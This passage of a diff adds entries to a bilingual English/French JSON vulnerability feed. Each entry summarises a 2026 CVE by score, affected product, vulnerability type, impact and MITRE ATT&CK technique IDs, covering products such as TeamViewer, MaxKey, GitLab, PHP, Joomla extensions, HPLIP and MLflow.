+          ],
+          "fr": [
+            "Autorisation incorrecte",
+            "Contrôle d'accès insuffisant"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Authorization defect in identity and API management platforms enabling access-control bypass, token theft or forgery, and unauthorised access to internal services and data. Actively exploited, with a CISA KEV remediation deadline of 7 December 2026.",
+          "fr": "Défaut d'autorisation dans les plateformes de gestion d'identité et d'API permettant le contournement des contrôles d'accès, le vol ou la forge de jetons et l'accès non autorisé aux services internes et aux données. Exploitation active, échéance de remédiation KEV au 7 décembre 2026."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078",
+          "T1528"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-125690",
+        "cvss_score": 10.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "TeamViewer Remote, TeamViewer Tensor, TeamViewer ONE",
+        "affected_product_vendor": "TeamViewer",
+        "vulnerability_type": {
+          "en": [
+            "Remote code execution",
+            "Vulnerability chain"
+          ],
+          "fr": [
+            "Exécution de code à distance",
+            "Chaîne de vulnérabilités"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Critical vulnerability chain allowing remote code execution on devices running TeamViewer, with high risk of full compromise. Server-side protection does not replace patching.",
+          "fr": "Chaîne de vulnérabilités critiques permettant l'exécution de code à distance sur les appareils équipés de TeamViewer, avec un risque élevé de compromission complète. La protection côté serveur ne remplace pas le correctif."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-137285",
+        "cvss_score": 10.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "HPE Aruba Networking Central On-Premises (COP) < 2.5.8.13",
+        "affected_product_vendor": "Hewlett Packard Enterprise",
+        "vulnerability_type": {
+          "en": [
+            "Improper access control",
+            "Unauthenticated administrative takeover"
+          ],
+          "fr": [
+            "Contrôle d'accès inadéquat",
+            "Prise de contrôle administratif non authentifiée"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unauthenticated attacker can take administrative control of the network management platform, modify configurations, access sensitive information and pivot to managed devices.",
+          "fr": "Un attaquant non authentifié peut prendre le contrôle administratif de la plateforme d'administration réseau, modifier les configurations, accéder à des informations sensibles et pivoter vers les équipements gérés."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-96784",
+        "cvss_score": 10.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MaxKey passkey registration interface < 4.2.0",
+        "affected_product_vendor": "dromara",
+        "vulnerability_type": {
+          "en": [
+            "Improper authentication (CWE-287)",
+            "Account takeover"
+          ],
+          "fr": [
+            "Authentification incorrecte (CWE-287)",
+            "Prise de contrôle de compte"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Authentication bypass in the passkey registration interface allows total takeover of the MaxKey administrator account, with downstream impact on SSO, OAuth/OIDC, SAML and CAS-integrated applications.",
+          "fr": "Contournement d'authentification dans l'interface d'enregistrement des passkeys permettant la prise de contrôle totale du compte administrateur MaxKey, avec impact sur les applications intégrées SSO, OAuth/OIDC, SAML et CAS."
+        },
+        "mitre_attack_ttps_id": [
+          "T1556",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-96783",
+        "cvss_score": 10.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MaxKey <= 4.1.12 (default JWKS keystore)",
+        "affected_product_vendor": "dromara",
+        "vulnerability_type": {
+          "en": [
+            "Hard-coded cryptographic key",
+            "Impersonation"
+          ],
+          "fr": [
+            "Clé cryptographique codée en dur",
+            "Usurpation d'identité"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "A hard-coded private key in the default JWKS keystore allows impersonation of any active user, including administrators, and modification of users, applications and authentication configuration.",
+          "fr": "Une clé privée codée en dur dans le keystore JWKS par défaut permet d'usurper tout utilisateur actif, administrateurs inclus, et de modifier utilisateurs, applications et configuration d'authentification."
+        },
+        "mitre_attack_ttps_id": [
+          "T1553",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-110264",
+        "cvss_score": 10.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "GitLab self-managed instances",
+        "affected_product_vendor": "GitLab",
+        "vulnerability_type": {
+          "en": [
+            "Remote code execution"
+          ],
+          "fr": [
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "CVSS 10.0 remote code execution on the GitLab server, enabling theft of source code and CI/CD secrets, pipeline and artefact tampering, and direct compromise of the build chain.",
+          "fr": "Exécution de code à distance CVSS 10,0 sur le serveur GitLab, permettant le vol de code source et de secrets CI/CD, l'altération des pipelines et artefacts, et la compromission directe de la chaîne de build."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1552.001"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-129817",
+        "cvss_score": 9.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Apache Submarine (all versions)",
+        "affected_product_vendor": "Apache Software Foundation",
+        "vulnerability_type": {
+          "en": [
+            "Authentication bypass",
+            "Authorization bypass"
+          ],
+          "fr": [
+            "Contournement d'authentification",
+            "Contournement d'autorisation"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "API access-control bypass allowing unauthorised operations on the machine-learning platform and exposure of data and workloads. No patch is planned; migration to a maintained alternative is required.",
+          "fr": "Contournement des contrôles d'accès API permettant des opérations non autorisées sur la plateforme machine learning et l'exposition des données et workloads. Aucun correctif n'est prévu ; une migration vers une alternative maintenue est nécessaire."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-64854",
+        "cvss_score": 9.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Versity Gateway (versitygw) < 1.7.0 with IAM LDAP configured",
+        "affected_product_vendor": "Versity",
+        "vulnerability_type": {
+          "en": [
+            "LDAP injection (CWE-90)",
+            "Pre-authentication"
+          ],
+          "fr": [
+            "Injection LDAP (CWE-90)",
+            "Pré-authentification"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Pre-authentication LDAP injection allows theft of S3 secret keys and directory attributes, then unauthorised access to object storage data with victim privileges. Remotely exploitable without authentication.",
+          "fr": "Injection LDAP pré-authentification permettant le vol de clés secrètes S3 et d'attributs d'annuaire, puis l'accès non autorisé aux données de stockage objet avec les privilèges des victimes. Exploitation distante sans authentification."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1552.001"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-82401",
+        "cvss_score": 9.6,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Gogs < 0.14.4-rc.1",
+        "affected_product_vendor": "Gogs",
+        "vulnerability_type": {
+          "en": [
+            "Argument injection",
+            "Arbitrary file write"
+          ],
+          "fr": [
+            "Injection d'arguments",
+            "Écriture arbitraire de fichiers"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Argument injection in git diff allows arbitrary server-side file write or corruption, denial of service and potential integrity compromise of the Gogs instance.",
+          "fr": "Injection d'arguments dans git diff permettant l'écriture ou la corruption arbitraire de fichiers serveur, un déni de service et une atteinte potentielle à l'intégrité de l'instance Gogs."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1565"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-96781",
+        "cvss_score": 9.4,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MaxKey OpenAPI POST /maxkey-open/api/idm/Users/changePassword < 4.2.0",
+        "affected_product_vendor": "dromara",
+        "vulnerability_type": {
+          "en": [
+            "Improper authentication (CWE-287)",
+            "Unauthorised password change"
+          ],
+          "fr": [
+            "Authentification incorrecte (CWE-287)",
+            "Changement de mot de passe non autorisé"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unauthenticated password change on the OpenAPI endpoint allows takeover of arbitrary accounts including the MaxKey administrator, with impact on all SSO-integrated systems.",
+          "fr": "Changement de mot de passe non authentifié sur l'endpoint OpenAPI permettant la prise de contrôle de comptes arbitraires dont l'administrateur MaxKey, avec impact sur tous les systèmes intégrés au SSO."
+        },
+        "mitre_attack_ttps_id": [
+          "T1556",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-145693",
+        "cvss_score": 9.3,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Exchange Server Subscription Edition (on-premises, OWA); Exchange 2016/2019 permanently vulnerable",
+        "affected_product_vendor": "Microsoft",
+        "vulnerability_type": {
+          "en": [
+            "Cross-site scripting (CWE-79)",
+            "Spoofing"
+          ],
+          "fr": [
+            "Scripting intersite (CWE-79)",
+            "Usurpation"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Improper neutralisation of input during web page generation in OWA allows arbitrary JavaScript execution in the victim's session, enabling mail reading and sending, BEC and internal pivoting. Actively exploited; no fix for out-of-support Exchange 2016/2019.",
+          "fr": "Neutralisation incorrecte des entrées lors de la génération de pages OWA permettant l'exécution de JavaScript arbitraire dans la session de la victime, la lecture et l'envoi de courriels, la fraude au président et le rebond interne. Exploitation active ; aucun correctif pour Exchange 2016/2019 hors support."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1566.002"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-144700",
+        "cvss_score": 9.3,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Octopus Deploy",
+        "affected_product_vendor": "Octopus Deploy",
+        "vulnerability_type": {
+          "en": [
+            "Server-side request forgery (SSRF)"
+          ],
+          "fr": [
+            "Falsification de requête côté serveur (SSRF)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "SSRF allowing disclosure of sensitive information, access to internal resources and internal network mapping from the deployment automation server.",
+          "fr": "SSRF permettant la divulgation d'informations sensibles, l'accès à des ressources internes et la cartographie du réseau interne depuis le serveur d'automatisation de déploiement."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1005"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-109618",
+        "cvss_score": 9.2,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "PHP interpreter < 8.2.35, 8.3.36, 8.4.27, 8.5.12",
+        "affected_product_vendor": "PHP Group",
+        "vulnerability_type": {
+          "en": [
+            "Memory corruption",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Corruption mémoire",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Memory corruption in the PHP interpreter leading to remote code execution in the web server context, compromise of PHP applications and pivoting to databases and internal services. Actively exploited.",
+          "fr": "Corruption mémoire dans l'interpréteur PHP conduisant à une exécution de code à distance dans le contexte du serveur web, compromission des applications PHP et pivot vers bases de données et services internes. Exploitation active."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-109619",
+        "cvss_score": 9.2,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "PHP interpreter < 8.2.35, 8.3.36, 8.4.27, 8.5.12",
+        "affected_product_vendor": "PHP Group",
+        "vulnerability_type": {
+          "en": [
+            "Memory corruption",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Corruption mémoire",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Second memory-corruption flaw in the PHP interpreter enabling remote code execution on PHP-hosting servers, theft of application secrets and lateral movement. Actively exploited.",
+          "fr": "Second défaut de corruption mémoire dans l'interpréteur PHP permettant une exécution de code à distance sur les serveurs hébergeant des applications PHP, le vol de secrets applicatifs et le mouvement latéral. Exploitation active."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-137399",
+        "cvss_score": 9.2,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla Easy Services Booking 1.0.0–6.2.3",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "SQL injection (CWE-89)"
+          ],
+          "fr": [
+            "Injection SQL (CWE-89)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Remotely exploitable SQL injection via externally synchronised calendar data, risking full database compromise and privilege escalation. CISA SSVC: automatable, total technical impact.",
+          "fr": "Injection SQL exploitable à distance via des données de calendrier synchronisées externes, avec risque de compromission totale de la base et d'élévation de privilèges. SSVC CISA : automatisable, impact technique total."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1005"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-136858",
+        "cvss_score": 9.1,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "JetBrains TeamCity On-Premises < 2026.1.7, 2026.2.3, 2026.3",
+        "affected_product_vendor": "JetBrains",
+        "vulnerability_type": {
+          "en": [
+            "Authentication bypass"
+          ],
+          "fr": [
+            "Contournement d'authentification"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Critical authentication bypass enabling build-chain compromise, secret theft, artefact tampering and code execution in CI/CD pipelines. Actively exploited.",
+          "fr": "Contournement d'authentification critique permettant la compromission de la chaîne de build, le vol de secrets, l'altération d'artefacts et l'exécution de code dans les pipelines CI/CD. Exploitation active."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-119327",
+        "cvss_score": 9.1,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "uv < 0.13.4",
+        "affected_product_vendor": "Astral",
+        "vulnerability_type": {
+          "en": [
+            "Improper certificate validation",
+            "Compromised CA trust"
+          ],
+          "fr": [
+            "Validation de certificat incorrecte",
+            "Confiance dans une AC compromise"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Improper certificate validation via a compromised certificate authority allows interception and alteration of HTTPS connections, data theft and integrity compromise.",
+          "fr": "Validation de certificat incorrecte via une autorité de certification compromise permettant l'interception et l'altération de connexions HTTPS, le vol de données et la compromission de l'intégrité."
+        },
+        "mitre_attack_ttps_id": [
+          "T1557",
+          "T1553"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-136384",
+        "cvss_score": 9.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomMap 1.0.0–6.0.1",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "Unrestricted file upload (CWE-434)"
+          ],
+          "fr": [
+            "Upload de fichier non restreint (CWE-434)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unrestricted upload of dangerous file types allowing web shell deployment and full compromise of the Joomla site. Remotely exploitable.",
+          "fr": "Upload non restreint de types de fichiers dangereux permettant le dépôt d'un web shell et la compromission complète du site Joomla. Exploitation distante possible."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1505"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-28797",
+        "cvss_score": 8.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "RAGFlow StringTransform",
+        "affected_product_vendor": "InfiniFlow",
+        "vulnerability_type": {
+          "en": [
+            "Server-side template injection (SSTI)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de template côté serveur (SSTI)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "SSTI in StringTransform leads to remote code execution with root privileges and full compromise of the RAGFlow instance.",
+          "fr": "Une SSTI dans StringTransform conduit à une exécution de code à distance avec privilèges root et à la compromission complète de l'instance RAGFlow."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-45312",
+        "cvss_score": 8.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "RAGFlow StringTransform",
+        "affected_product_vendor": "InfiniFlow",
+        "vulnerability_type": {
+          "en": [
+            "Server-side template injection (SSTI)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de template côté serveur (SSTI)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Second SSTI path in RAGFlow StringTransform yielding root-level code execution and complete instance compromise.",
+          "fr": "Second chemin SSTI dans RAGFlow StringTransform aboutissant à une exécution de code au niveau root et à la compromission complète de l'instance."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-141203",
+        "cvss_score": 8.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomRecipe 1.0.0–6.10.2",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "External control of file name or path (CWE-73)",
+            "Arbitrary file deletion"
+          ],
+          "fr": [
+            "Contrôle externe du nom de fichier ou du chemin (CWE-73)",
+            "Suppression arbitraire de fichiers"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Unauthenticated arbitrary file deletion enabling site unavailability, data loss or persistent denial of service. Remotely exploitable.",
+          "fr": "Suppression arbitraire de fichiers non authentifiée pouvant entraîner une indisponibilité du site, une perte de données ou un déni de service persistant. Exploitation distante possible."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1485"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-104883",
+        "cvss_score": 8.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Contao 5.0.0–5.3.50 and 5.7.12",
+        "affected_product_vendor": "Contao",
+        "vulnerability_type": {
+          "en": [
+            "Privilege escalation",
+            "PHP code execution"
+          ],
+          "fr": [
+            "Élévation de privilèges",
+            "Exécution de code PHP"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Privilege escalation allowing arbitrary PHP code execution and full compromise of the Contao installation by bypassing privilege restrictions.",
+          "fr": "Élévation de privilèges permettant l'exécution de code PHP arbitraire et la compromission complète de l'installation Contao en contournant les restrictions de privilèges."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-137400",
+        "cvss_score": 8.7,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomHelpdesk 1.0.0–6.5.37",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "SQL injection (CWE-89)"
+          ],
+          "fr": [
+            "Injection SQL (CWE-89)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "SQL injection allowing read, modification or deletion of Joomla database content, with privilege escalation and exfiltration of tickets and account data.",
+          "fr": "Injection SQL permettant la lecture, la modification ou la suppression du contenu de la base Joomla, avec élévation de privilèges et exfiltration de tickets et de données de comptes."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1005"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-136385",
+        "cvss_score": 8.7,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Joomla JoomCRM 1.0.0–6.4.7",
+        "affected_product_vendor": "JoomBoost",
+        "vulnerability_type": {
+          "en": [
+            "Authenticated SQL injection (CWE-89)"
+          ],
+          "fr": [
+            "Injection SQL authentifiée (CWE-89)"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Authenticated SQL injection allowing a malicious CRM user or an attacker with valid credentials to read or modify all Joomla database data, including other users' records.",
+          "fr": "Injection SQL authentifiée permettant à un utilisateur CRM malveillant ou à un attaquant disposant d'identifiants valides de lire ou modifier toutes les données de la base Joomla, y compris celles d'autres utilisateurs."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1078"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-123979",
+        "cvss_score": 8.7,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "HP Linux Imaging and Printing (HPLIP)",
+        "affected_product_vendor": "HP",
+        "vulnerability_type": {
+          "en": [
+            "Heap-based buffer overflow",
+            "Denial of service"
+          ],
+          "fr": [
+            "Débordement de tampon basé sur le tas",
+            "Déni de service"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Heap-based buffer overflow in HPLIP causing printing service unavailability and potential compromise of the Linux host.",
+          "fr": "Débordement de tampon basé sur le tas dans HPLIP provoquant l'indisponibilité des services d'impression et une compromission potentielle de l'hôte Linux."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1203"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-123983",
+        "cvss_score": 8.6,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "HP Linux Imaging and Printing (HPLIP)",
+        "affected_product_vendor": "HP",
+        "vulnerability_type": {
+          "en": [
+            "Command injection",
+            "Privilege escalation",
+            "Buffer overflow"
+          ],
+          "fr": [
+            "Injection de commandes",
+            "Élévation de privilèges",
+            "Débordement de tampon"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Command injection, privilege escalation, buffer overflow and denial of service in HPLIP enabling arbitrary code execution and host compromise.",
+          "fr": "Injection de commandes, élévation de privilèges, débordement de tampon et déni de service dans HPLIP permettant l'exécution de code arbitraire et la compromission de l'hôte."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1068"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-123980",
+        "cvss_score": 8.6,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "HP Linux Imaging and Printing (HPLIP)",
+        "affected_product_vendor": "HP",
+        "vulnerability_type": {
+          "en": [
+            "Heap-based buffer overflow",
+            "Privilege escalation"
+          ],
+          "fr": [
+            "Débordement de tampon basé sur le tas",
+            "Élévation de privilèges"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Heap-based buffer overflow in HPLIP enabling arbitrary code execution, privilege escalation and printing service unavailability on Linux hosts.",
+          "fr": "Débordement de tampon basé sur le tas dans HPLIP permettant l'exécution de code arbitraire, l'élévation de privilèges et l'indisponibilité des services d'impression sur les hôtes Linux."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1068"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-62970",
+        "cvss_score": 8.6,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Nextcloud MCP Server < 0.126.4",
+        "affected_product_vendor": "Nextcloud",
+        "vulnerability_type": {
+          "en": [
+            "Authentication bypass",
+            "Cross-user scope tampering"
+          ],
+          "fr": [
+            "Contournement d'authentification",
+            "Altération de scopes inter-utilisateurs"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Authentication bypass and cross-user scope tampering allowing modification of another user's permissions, metadata leakage and denial of service for the victim.",
+          "fr": "Contournement d'authentification et altération de scopes inter-utilisateurs permettant de modifier les autorisations d'un autre utilisateur, une fuite de métadonnées et un déni de service pour la victime."
+        },
+        "mitre_attack_ttps_id": [
+          "T1078",
+          "T1098"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-96782",
+        "cvss_score": 8.4,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MaxKey user management API < 4.2.0",
+        "affected_product_vendor": "dromara",
+        "vulnerability_type": {
+          "en": [
+            "Improper authorization (CWE-863)",
+            "Tenant isolation bypass"
+          ],
+          "fr": [
+            "Autorisation incorrecte (CWE-863)",
+            "Contournement de l'isolation des tenants"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Tenant isolation bypass allowing access to other tenants' account security information, disruption of second factors and login denial for victim users.",
+          "fr": "Contournement de l'isolation des tenants permettant d'accéder aux informations de sécurité des comptes d'autres tenants, de perturber le second facteur et de bloquer la connexion des utilisateurs victimes."
+        },
+        "mitre_attack_ttps_id": [
+          "T1078",
+          "T1098"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-77476",
+        "cvss_score": 8.4,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MaxKey CAS 1.0/2.0/3.0 ticket validation < 4.2.0",
+        "affected_product_vendor": "dromara",
+        "vulnerability_type": {
+          "en": [
+            "Improper authorization (CWE-863)",
+            "Per-application access control bypass"
+          ],
+          "fr": [
+            "Autorisation incorrecte (CWE-863)",
+            "Contournement du contrôle d'accès par application"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Per-application access control bypass allowing unauthorised access to downstream CAS applications under the user's identity and exposure of business data.",
+          "fr": "Contournement du contrôle d'accès par application permettant un accès non autorisé aux applications CAS downstream sous l'identité de l'utilisateur et l'exposition de données métier."
+        },
+        "mitre_attack_ttps_id": [
+          "T1078",
+          "T1556"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-67534",
+        "cvss_score": 8.4,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "FrontMCP < 1.5.7",
+        "affected_product_vendor": "AgentFront",
+        "vulnerability_type": {
+          "en": [
+            "Path traversal (CWE-22)",
+            "Supply-chain code execution"
+          ],
+          "fr": [
+            "Traversée de chemin (CWE-22)",
+            "Exécution de code via la chaîne d'approvisionnement"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Path traversal during package installation lets a malicious MCP package overwrite developer-owned files before confirmation, risking code execution via scripts, hooks or configuration files.",
+          "fr": "Une traversée de chemin lors de l'installation de paquets permet à un paquet MCP malveillant d'écraser des fichiers de l'utilisateur avant confirmation, avec un risque d'exécution de code via scripts, hooks ou fichiers de configuration."
+        },
+        "mitre_attack_ttps_id": [
+          "T1195",
+          "T1204.002"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-126195",
+        "cvss_score": 8.0,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "Ray < 2.57.0",
+        "affected_product_vendor": "Anyscale",
+        "vulnerability_type": {
+          "en": [
+            "Deserialization of untrusted data",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Désérialisation de données non fiables",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Hard-coded allow_pickle=True enables deserialisation of untrusted .npy files, leading to arbitrary code execution in the Ray pipeline and theft of cloud credentials.",
+          "fr": "Le paramètre allow_pickle=True codé en dur permet la désérialisation de fichiers .npy non fiables, aboutissant à une exécution de code arbitraire dans le pipeline Ray et au vol d'identifiants cloud."
+        },
+        "mitre_attack_ttps_id": [
+          "T1190",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-134000",
+        "cvss_score": 7.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MLflow _load_spark_connect_model",
+        "affected_product_vendor": "LF AI & Data / MLflow",
+        "vulnerability_type": {
+          "en": [
+            "Code injection (CWE-94)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de code (CWE-94)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Code injection when loading Spark Connect models allows arbitrary code execution on the MLflow server or data scientist workstation, theft of registry secrets and model tampering.",
+          "fr": "Injection de code lors du chargement de modèles Spark Connect permettant l'exécution de code arbitraire sur le serveur MLflow ou le poste du data scientist, le vol de secrets du registry et l'altération des modèles."
+        },
+        "mitre_attack_ttps_id": [
+          "T1195",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-133999",
+        "cvss_score": 7.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MLflow PyFunc _load_context_model_and_signature",
+        "affected_product_vendor": "LF AI & Data / MLflow",
+        "vulnerability_type": {
+          "en": [
+            "Code injection (CWE-94)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de code (CWE-94)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Code injection in PyFunc model loading enables arbitrary code execution on MLflow infrastructure, secret compromise and tampering with models and training results.",
+          "fr": "Injection de code dans le chargement de modèles PyFunc permettant l'exécution de code arbitraire sur l'infrastructure MLflow, la compromission de secrets et l'altération des modèles et résultats d'entraînement."
+        },
+        "mitre_attack_ttps_id": [
+          "T1195",
+          "T1059"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-133998",
+        "cvss_score": 7.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MLflow LlamaIndex model loading via load_model",
+        "affected_product_vendor": "LF AI & Data / MLflow",
+        "vulnerability_type": {
+          "en": [
+            "Code injection (CWE-94)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de code (CWE-94)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Code injection when loading LlamaIndex models allows arbitrary code execution, theft of LLM API keys and secrets, and tampering with inference outputs.",
+          "fr": "Injection de code lors du chargement de modèles LlamaIndex permettant l'exécution de code arbitraire, le vol de clés d'API LLM et de secrets, et l'altération des sorties d'inférence."
+        },
+        "mitre_attack_ttps_id": [
+          "T1195",
+          "T1552.001"
+        ]
+      },
+      {
+        "cve_id": "CVE-2026-133997",
+        "cvss_score": 7.8,
+        "epss_score": "N/A",
+        "cisa_kev": false,
+        "affected_product": "MLflow PyFunc configuration parsing (loader_module)",
+        "affected_product_vendor": "LF AI & Data / MLflow",
+        "vulnerability_type": {
+          "en": [
+            "Code injection (CWE-94)",
+            "Remote code execution"
+          ],
+          "fr": [
+            "Injection de code (CWE-94)",
+            "Exécution de code à distance"
+          ]
+        },
+        "vulnerability_description": {
+          "en": "Code injection via the loader_module parameter in PyFunc configuration files enables arbitrary code execution, secret theft and model pipeline tampering.",
+          "fr": "Injection de code via le paramètre loader_module des fichiers de configuration PyFunc permettant l'exécution de code arbitraire, le vol de secrets et l'altération des pipelines de modèles."
+        },
+        "mitre_attack_ttps_id": [
+          "T1195",
+          "T1059"
